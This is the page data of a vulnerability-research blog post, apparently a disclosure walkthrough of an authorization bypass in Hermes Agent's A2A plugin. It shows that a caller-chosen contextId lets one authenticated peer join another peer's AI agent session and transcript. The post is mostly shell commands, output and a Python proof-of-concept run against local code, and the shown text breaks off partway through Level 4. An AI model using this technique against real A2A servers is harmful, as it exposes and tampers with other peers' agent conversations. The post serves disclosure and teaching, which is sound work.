@@ -1,0 +1,721 @@
+2:"$Sreact.fragment"
+3:I[7121,[],""]
+4:I[4581,[],""]
+b:"static/chunks/500-fc3b64d9ff4a32a7.js"
+c:"static/chunks/app/writing/%5Bslug%5D/page-e25781ce782603f2.js"
+d:I[8500,["500","$b","851","$c"],""]
+e:"MobileNavigation"
+f:I[7549,["500","$b","851","$c"],"$e"]
+19:"ViewportBoundary"
+1a:I[484,[],"$19"]
+1b:"MetadataBoundary"
+1c:I[484,[],"$1b"]
+1d:"$Sreact.suspense"
+:HL["/writing/covers/hermes-agent-a2a-contextid-session-join.webp","image",{"fetchPriority":"high"}]
+6:X
+6:C
+7:X
+a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","/research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","/writing",{"href":"/writing","prefetch":false,"aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","prefetch":false,"children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=reviews#writing-search-title","children":"Vulnerability research"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Vulnerability research"}],["$","h1",null,{"children":"Hermes Agent: Joining Another Peer's AI Session With One JSON Field"}],["$","p",null,{"className":"article-dek","children":"How one caller-picked JSON field let any A2A peer join another peer's Hermes Agent session, shown step by step with every command and its real output."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-editorial","data-article-signal-kind":"editorial","aria-label":"Article summary","children":[null,null,null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Editorial record"}],["$","strong",null,{"children":"Vulnerability research"}],["$","small",null,{"children":["Abdullah Kareem"," · ","CyberKareem"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-12-10T12:02:00.000Z","children":"10 Dec 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Reading time"}],["$","dd",null,{"children":[30," min"]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":["$","span",null,{"children":["Published source record",null]}]}]]]}]]}],["$","figure",null,{"className":"article-cover article-cover-editorial","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hermes-agent-a2a-contextid-session-join.webp","width":1600,"height":900,"alt":"Cover: two agent icons, one black and one copper, both connected to a single session window marked with one shared key, next to a transcript file holding a copper line and a blue shield for the fix.","loading":"eager","decoding":"async","fetchPriority":"high"}]}],"$L10"]}]]}],"$L11","$L12"]}],"$L13"]}],"$L14","$L15"],["$L16"],"$L17"]}],"p":"$@18","v":null,"s":"$7"}}]]
+8:[["children",{"s":{"n":"slug","t":"d","k":"hermes-agent-a2a-contextid-session-join","s":[]},"h":65632,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@9","v":"$6","s":"$7"},"c":"$Qa"}]]
+1:[["children",{"s":"writing","h":131136,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@5","v":"$6","s":"$7"},"c":"$Q8"}]]
+0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1a",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1c",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1d",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hermes Agent: Joining Another Peer's AI Session With One JSON Field | CyberKareem"}],["$","meta","1",{"name":"description","content":"How one caller-picked JSON field let any A2A peer join another peer's Hermes Agent session, shown step by step with every command and its real output."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"index, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hermes-agent-a2a-contextid-session-join/"}],["$","meta","12",{"property":"og:title","content":"Hermes Agent: Joining Another Peer's AI Session With One JSON Field"}],["$","meta","13",{"property":"og:description","content":"How one caller-picked JSON field let any A2A peer join another peer's Hermes Agent session, shown step by step with every command and its real output."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hermes-agent-a2a-contextid-session-join/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hermes-agent-a2a-contextid-session-join.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hermes-agent-a2a-contextid-session-join.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hermes Agent: Joining Another Peer's AI Session With One JSON Field | Vulnerability research by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-12-10T12:02:00.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-12-10T12:02:00.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hermes Agent: Joining Another Peer's AI Session With One JSON Field"}],["$","meta","30",{"name":"twitter:description","content":"How one caller-picked JSON field let any A2A peer join another peer's Hermes Agent session, shown step by step with every command and its real output."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hermes-agent-a2a-contextid-session-join.png"}],"$L1e","$L1f","$L20","$L21","$L22","$L23","$L24","$L25","$L26"]}]}],null]}],null]}],"p":"$@27","v":null,"s":"$7"}},"a":"$@28","u":"$@29","b":"kHiSy6nh2Oi4eoYjzcSJD"}
+2a:"ArticleReadingGuide"
+2b:I[8945,["500","$b","851","$c"],"$2a"]
+2e:I[484,[],"OutletBoundary"]
+30:I[6869,[],"IconMark"]
+:HL["/_next/static/css/e41a53810bf6bdce.css","style"]
+10:["$","figcaption",null,{"children":[["$","span",null,{"children":"Two peers, one caller-picked contextId, one shared session."}],["$","a",null,{"href":"https://cyberkareem.com/writing/hermes-agent-a2a-contextid-session-join","target":"_blank","rel":"nofollow noopener noreferrer","children":["Generated project cover"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]
+11:["$","div",null,{"className":"article-rule"}]
+2c:T11d2c,<p>Hermes Agent lets AI agents talk to each other over A2A, the agent-to-agent protocol. Every A2A conversation has a <code>contextId</code>, a handle the caller can pick and send in the request body (leave it out and the server mints one). In September I found that this one field was the entire session identity. Any other authenticated peer who sent Alice's <code>contextId</code> had their messages run inside Alice's agent session and written into Alice's transcript on disk. Getting that <code>contextId</code> took one request, too, because the task list handed every peer's tasks, replies included, to whoever asked.</p>
+<p>I reported it on Sep 10, 2026 as GHSA-5rjr-p3gr-m6xx (GHSA is GitHub's security advisory format). The fix was merged on Dec 10, 2026, and the advisory was closed a couple of hours later without being published and without a CVE. So this post is the public record, and it shows its work: every command below runs on your own machine against their public code, and every output is pasted from a real run. Nothing touches anyone's running Hermes server. The lab listens on 127.0.0.1, and the only network calls are two <code>git fetch</code> downloads and read-only GitHub API lookups.</p>
+<table tabindex="0" aria-label="Article data table">
+<thead>
+<tr>
+<th scope="col"></th>
+<th scope="col"></th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Advisory</td>
+<td>GHSA-5rjr-p3gr-m6xx (closed, never published, no CVE)</td>
+</tr>
+<tr>
+<td>Project</td>
+<td>NousResearch/hermes-agent, the bundled A2A platform plugin</td>
+</tr>
+<tr>
+<td>Weakness</td>
+<td>CWE-639, Authorization Bypass Through User-Controlled Key</td>
+</tr>
+<tr>
+<td>Severity</td>
+<td>High, CVSS 3.1 score 8.1 as I filed it (AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N)</td>
+</tr>
+<tr>
+<td>Reported</td>
+<td>Sep 10, 2026, against commit 67764dc</td>
+</tr>
+<tr>
+<td>Fixed</td>
+<td>PR #167141, merged to main on Dec 10, 2026 (merge commit 878c2ae)</td>
+</tr>
+<tr>
+<td>Still affected</td>
+<td>Builds of main before that merge, including the v1.0.0 stable release from Dec 8, 2026</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p><strong>If you run this:</strong> it matters when more than one caller identity can reach your A2A server, meaning several named peers in <code>A2A_PEER_TOKENS</code>, or named peers plus a shared <code>A2A_BEARER_TOKEN</code>. As I write this, no stable release has the fix. Canary builds from <code>canary.20261210T022429Z-v1.0.0</code> on do, and a source install can follow them with <code>hermes update --set-channel canary</code> and then <code>hermes update</code>. After upgrading, start fresh conversations: the fixed README says conversation logs from before the upgrade have no owner, and the first caller to send to one claims it. The fix PR also lists that the agent's own <code>a2a_history</code> tool isn't filtered by peer yet.</p>
+</blockquote>
+<p><strong>How to play:</strong> five levels at 100 XP each, a 50 XP side quest, a boss worth 300 XP over four phases, and a four-question quiz at 50 XP a question, so 1,050 XP max. You bank a level's XP when your output matches mine, give or take random ids, timestamps, version numbers and your own home folder. Keep score in your head, the page won't.</p>
+<p><strong>What you need:</strong> macOS or Linux, <code>git</code>, <code>curl</code>, <code>jq</code>, and a Python from 3.11 to 3.13. I used Homebrew's <code>python3.13</code> on a Mac; <code>python3.12</code> or <code>python3.11</code> works too, just swap the name. Budget ten minutes, most of it waiting on two <code>git fetch</code> calls. The <code>gh</code> CLI is optional, for one command near the end that only works for me anyway.</p>
+<h2 id="tutorial-a2a-in-one-minute">Tutorial: A2A in one minute</h2>
+<p>An A2A server is an agent that other agents can send work to. A remote peer POSTs a JSON-RPC <code>message/send</code> request, the server hands the text to its own agent, and the reply comes back as a task. If the peer wants a multi-turn conversation, it sends the same <code>contextId</code> again and the server keeps the conversation going.</p>
+<p>Hermes ships an A2A server as a bundled platform plugin. To let more than one remote agent in, the operator gives each peer its own token with <code>A2A_PEER_TOKENS="alice:tok1,bob:tok2"</code>, so every request is authenticated as a named peer. That's the setup this whole post is about: two peers, Alice and Mallory, each with their own valid token. Mallory never gets Alice's token. She doesn't need it.</p>
+<h2 id="level-1-loot-the-september-code-100-xp">Level 1: Loot the September code (+100 XP)</h2>
+<p>Pin the exact commit I reported against, so none of this rots:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 1"><code class="language-terminal" data-language="terminal">mkdir -p ~/hermes-a2a &amp;&amp; cd ~/hermes-a2a
+git init -q
+git remote add origin https://github.com/NousResearch/hermes-agent.git
+git fetch -q --depth 1 origin 67764dc0863349a384c16425e73ee8571f3a94b7
+git checkout -q FETCH_HEAD
+git log -1 --format='%h %cd %s' --date=iso-strict
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 2"><code class="language-output" data-language="output">67764dc 2026-09-10T05:09:15-07:00 test(desktop): poll the autosave test with vi.waitFor under fake timers
+</code></pre></figure>
+<p>Before touching any code, read the rule the project wrote for itself. Every line number in this post comes from the pinned commits, found with <code>grep -n</code> on a function or heading name, like this:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 3"><code class="language-terminal" data-language="terminal">grep -n '^### 2.6' SECURITY.md
+sed -n 210,217p SECURITY.md
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 4"><code class="language-output" data-language="output">171:### 2.6 External Surfaces
+3. **Session identifiers are routing handles, not authorization
+   boundaries.** Knowing another caller's session ID does not grant
+   access to their approvals or output; authorization is always
+   re-checked against the allowlist (or OS-level equivalent).
+4. **Within the authorized set, all callers are equally trusted.**
+   Hermes Agent does not model per-caller capabilities inside a
+   single adapter. Operators who need capability separation should
+   run separate agent instances with separate allowlists.
+</code></pre></figure>
+<p>Rule 3 is the property this bug breaks: knowing another caller's session id must not get you their output. Rule 4 says callers inside the allowlist are equally trusted, which sounds like it could excuse the bug, and I answered that in the report. Rule 3 is written for exactly this case, one caller's session id opening another caller's output, and the adapter itself treats peers as strangers: it wraps every inbound message in a warning that the peer's text is untrusted input. The plugin's README also says who a peer is:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 5"><code class="language-terminal" data-language="terminal">grep -n -A2 'Per-peer tokens' plugins/platforms/a2a/README.md
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 6"><code class="language-output" data-language="output">60:- **Per-peer tokens**: `A2A_PEER_TOKENS="alice:tok1,bob:tok2"` gives each
+61-  remote agent its own credential; that authenticated name (never anything
+62-  in the request body) drives rate limiting, trust, and audit.
+</code></pre></figure>
+<p>"Never anything in the request body." Keep that line in your pocket for the next level.</p>
+<h2 id="level-2-follow-the-contextid-100-xp">Level 2: Follow the contextId (+100 XP)</h2>
+<p>Three stops. First, where the <code>contextId</code> comes from:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 7"><code class="language-terminal" data-language="terminal">grep -n -A3 'def extract_context_id' plugins/platforms/a2a/protocol.py
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 8"><code class="language-output" data-language="output">186:def extract_context_id(params: dict) -&gt; str:
+187-    """v1.0 puts contextId inside the Message; tolerate legacy top-level."""
+188-    msg = params.get("message") or {}
+189-    return (str(msg.get("contextId") or "") if isinstance(msg, dict) else "") or str(params.get("contextId") or "")
+</code></pre></figure>
+<p>Straight out of the request body, with no check on who sent it. Second, where the adapter uses it:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 9"><code class="language-terminal" data-language="terminal">grep -n 'extract_context_id(params)\|chat_id=context_id' plugins/platforms/a2a/adapter.py
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 10"><code class="language-output" data-language="output">499:        context_id = protocol.extract_context_id(params) or protocol.new_context_id()
+524:                             source=self.build_source(chat_id=context_id, chat_name=f"a2a:{peer}", chat_type="dm", user_id=peer, user_name=peer))
+</code></pre></figure>
+<p>Line 499 takes the caller's <code>contextId</code> (or mints a fresh one if there isn't one). Line 524 builds the message source with <code>chat_id=context_id</code> and <code>user_id=peer</code>, where <code>peer</code> is the authenticated name from the token. So the adapter does pass the right identity along. It hands the session code everything it needs.</p>
+<p>Third stop, the function that turns that source into a session key, <code>build_session_key</code> in <code>gateway/session.py</code>. Here's its DM (direct message) branch:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 11"><code class="language-terminal" data-language="terminal">sed -n 653,666p gateway/session.py
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 12"><code class="language-output" data-language="output">    is_dm = source.chat_type == "dm"
+    chat_id = source.chat_id
+    if is_dm and source.platform == Platform.WHATSAPP:
+        chat_id = canonical_whatsapp_identifier(chat_id)
+    # Discord auto-thread continuity: key a channel-initiating message on the thread it WILL be
+    # delivered into (prospective_thread_id), and normalize the chat_type slot to "thread" so
+    # in-thread follow-ups byte-match. A real thread_id always wins. DMs use thread_id only.
+    thread_id = source.thread_id or (None if is_dm else source.prospective_thread_id)
+    chat_type_slot = "thread" if thread_id and not source.thread_id else source.chat_type
+    if is_dm:
+        # No chat_id: fall back to the sender id before the bare per-platform sink, or every
+        # chat_id-less DM shares one agent.
+        isolate_user = not chat_id
+    else:
+</code></pre></figure>
+<p>There it is: <code>isolate_user = not chat_id</code>. For a DM, the sender only goes into the key when there is <strong>no</strong> <code>chat_id</code>. On Telegram or Discord that's fine, because the platform picks the <code>chat_id</code> and every DM channel already belongs to one user. On A2A, <code>chat_id</code> is the <code>contextId</code>, and the caller picks that. So the sender never makes it into the key. Same function, two very different trust models, one assumption.</p>
+<h2 id="level-3-the-one-function-test-100-xp">Level 3: The one-function test (+100 XP)</h2>
+<p>This is the whole technique, and it's the part I'd steal if I were you: find the one function that builds the session key, import it, and call it twice with two different principals (authenticated callers) and the same caller-supplied id. If the keys match, two users share one session. No server, no proxy, no fuzzing.</p>
+<p>Save the test as <code>poc_contextid.py</code> in the repo folder:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 13"><code class="language-terminal" data-language="terminal">cat &gt; poc_contextid.py &lt;&lt;'EOF'
+#!/usr/bin/env python3
+"""GHSA-5rjr-p3gr-m6xx: the A2A contextId is the whole session identity."""
+import sys
+
+sys.path.insert(0, sys.argv[1])  # path to a hermes-agent checkout
+from gateway.session import Platform, SessionSource, build_session_key
+
+A2A = Platform("a2a")          # plugin platform, created on demand
+CTX = "ctx-alice-private-001"  # the contextId Alice's agent picked
+
+
+def key(peer, ctx):
+    """What adapter.py:524 builds: chat_id = the caller's contextId, user_id = the authed peer."""
+    return build_session_key(SessionSource(
+        platform=A2A, chat_id=ctx, chat_name=f"a2a:{peer}",
+        chat_type="dm", user_id=peer, user_name=peer))
+
+
+alice, mallory = key("alice-corp", CTX), key("mallory-evil", CTX)
+print("THE BUG: two authenticated peers, one caller-supplied contextId")
+print(f"  alice-corp   -&gt; {alice}")
+print(f"  mallory-evil -&gt; {mallory}")
+print(f"  same session key?         {alice == mallory}")
+print(f"  peer name anywhere in it? {'alice-corp' in alice or 'mallory-evil' in alice}")
+print()
+print("CONTROLS: proof it's a bug, not the design")
+other = key("alice-corp", "ctx-something-else")
+print(f"  [1] new contextId, new key?          {alice != other}  ({other})")
+no_ctx_alice, no_ctx_mallory = key("alice-corp", ""), key("mallory-evil", "")
+print(f"  [2] no contextId, one key per peer?  {no_ctx_alice != no_ctx_mallory}")
+print(f"      alice-corp   -&gt; {no_ctx_alice}")
+print(f"      mallory-evil -&gt; {no_ctx_mallory}")
+EOF
+</code></pre></figure>
+<p>Now run it with the Python that ships with macOS. The <code>-s</code> keeps your own user packages out of it, so you see what a clean Mac sees:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 14"><code class="language-terminal" data-language="terminal">/usr/bin/python3 -s poc_contextid.py .
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 15"><code class="language-output" data-language="output">Traceback (most recent call last):
+  File "/Users/cyberkareem/hermes-a2a/poc_contextid.py", line 6, in &lt;module&gt;
+    from gateway.session import Platform, SessionSource, build_session_key
+  File "/Users/cyberkareem/hermes-a2a/./gateway/__init__.py", line 4, in &lt;module&gt;
+    from .config import GatewayConfig, PlatformConfig, HomeChannel, load_gateway_config
+  File "/Users/cyberkareem/hermes-a2a/./gateway/config.py", line 14, in &lt;module&gt;
+    from hermes_cli.config import get_hermes_home
+  File "/Users/cyberkareem/hermes-a2a/./hermes_cli/config.py", line 24, in &lt;module&gt;
+    import yaml
+ModuleNotFoundError: No module named 'yaml'
+</code></pre></figure>
+<p>That blew up, and not in the good way. That's the side quest.</p>
+<h3 id="side-quest-the-python-trap-50-xp-and-don-t-skip-it-everything-after-this-runs-from-the-venv-it-builds">Side quest: The Python trap (+50 XP, and don't skip it: everything after this runs from the venv it builds)</h3>
+<p>This one bit me during the original hunt, so here's the shortcut. The Mac's built-in <code>python3</code> has none of the repo's dependencies, and it's too old anyway: the repo wants 3.11 to 3.13 and uses <code>str | None</code> type hints, which 3.9 can't run.</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 16"><code class="language-terminal" data-language="terminal">/usr/bin/python3 -V
+grep -n 'requires-python' pyproject.toml
+grep -n '"pyyaml\|"ruamel' pyproject.toml
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 17"><code class="language-output" data-language="output">Python 3.9.6
+9:# Python from `requires-python`, and an inherited `UV_PYTHON` env var (or a
+15:requires-python = "&gt;=3.11,&lt;3.14"
+47:  "pyyaml==6.0.3",
+48:  "ruamel.yaml==0.18.17",
+</code></pre></figure>
+<p>The import chain this post touches needs the two YAML libraries pinned above, and nothing else. So make one small virtualenv with exactly those, and use it for every run from here on. (No <code>python3.13</code>? Use <code>python3.12</code> or <code>python3.11</code>, and on Debian or Ubuntu install the matching <code>python3.X-venv</code> package first.)</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 18"><code class="language-terminal" data-language="terminal">python3.13 -m venv ~/hermes-a2a-venv
+~/hermes-a2a-venv/bin/pip install -q --disable-pip-version-check pyyaml==6.0.3 ruamel.yaml==0.18.17
+~/hermes-a2a-venv/bin/python -V
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 19"><code class="language-output" data-language="output">Python 3.13.14
+</code></pre></figure>
+<p>Side quest cleared. Back to the test. <code>HERMES_HOME</code> points Hermes at a scratch folder, because importing its code creates a <code>~/.hermes</code> folder otherwise:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 20"><code class="language-terminal" data-language="terminal">HERMES_HOME="$PWD/lab-home" ~/hermes-a2a-venv/bin/python poc_contextid.py .
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 21"><code class="language-output" data-language="output">THE BUG: two authenticated peers, one caller-supplied contextId
+  alice-corp   -&gt; agent:main:a2a:dm:ctx-alice-private-001
+  mallory-evil -&gt; agent:main:a2a:dm:ctx-alice-private-001
+  same session key?         True
+  peer name anywhere in it? False
+
+CONTROLS: proof it's a bug, not the design
+  [1] new contextId, new key?          True  (agent:main:a2a:dm:ctx-something-else)
+  [2] no contextId, one key per peer?  True
+      alice-corp   -&gt; agent:main:a2a:dm:alice-corp
+      mallory-evil -&gt; agent:main:a2a:dm:mallory-evil
+</code></pre></figure>
+<p>Two different authenticated peers, one session key, and the peer's name appears nowhere in it.</p>
+<p>The controls are the part I'd push hardest if you write up something like this. Anyone can print two equal strings and call it a vulnerability. Control <strong>[1]</strong> shows the key really does follow the <code>contextId</code>. Control <strong>[2]</strong> shows the same function knows how to give each DM sender their own key: with no <code>chat_id</code>, it keys on the sender. The A2A adapter never takes that branch, because it always passes a <code>chat_id</code>, either the caller's <code>contextId</code> or a fresh random one. So per-peer isolation was right there, one branch away, and the adapter's input went around it. Is that a bug or a design choice? The README line from Level 1 says a peer is its token, "never anything in the request body", and the maintainers' own fix makes each peer own its contexts. That settles it for me.</p>
+<p>One gotcha from writing that test: <code>Platform</code> has no <code>a2a</code> member if you list it. The a2a platform comes from a bundled plugin and is created on demand, so <code>Platform("a2a")</code> works but searching the enum for it finds nothing:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 22"><code class="language-terminal" data-language="terminal">HERMES_HOME="$PWD/lab-home" ~/hermes-a2a-venv/bin/python -c 'import sys; sys.path.insert(0, "."); from gateway.session import Platform; print(len(list(Platform)), "a2a" in [p.value for p in Platform], repr(Platform("a2a")))'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 23"><code class="language-output" data-language="output">24 False &lt;Platform.A2A: 'a2a'&gt;
+</code></pre></figure>
+<p>Twenty-four built-in platforms, plus plugins like a2a, and every chat-platform adapter gets its session key from that one function. Remember that when you reach Patch day.</p>
+<h2 id="level-4-follow-the-key-to-its-sinks-100-xp">Level 4: Follow the key to its sinks (+100 XP)</h2>
+<p>A sink is anywhere the key ends up being used. A shared session would be bad enough on its own, but the same <code>contextId</code> also picks a file on disk and a queue of waiting replies. First, where the transcript file goes:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 24"><code class="language-terminal" data-language="terminal">grep -n -A2 'def _conv_path' plugins/platforms/a2a/protocol.py
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 25"><code class="language-output" data-language="output">438:def _conv_path(context_id: str) -&gt; Path:
+439-    safe = "".join(c for c in (context_id or "default") if c.isalnum() or c in "-_") or "default"
+440-    return _hermes_home() / "a2a_conversations" / f"{safe}.jsonl"
+</code></pre></figure>
+<p>And what gets written to it:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 26"><code class="language-terminal" data-language="terminal">sed -n 443,451p plugins/platforms/a2a/protocol.py
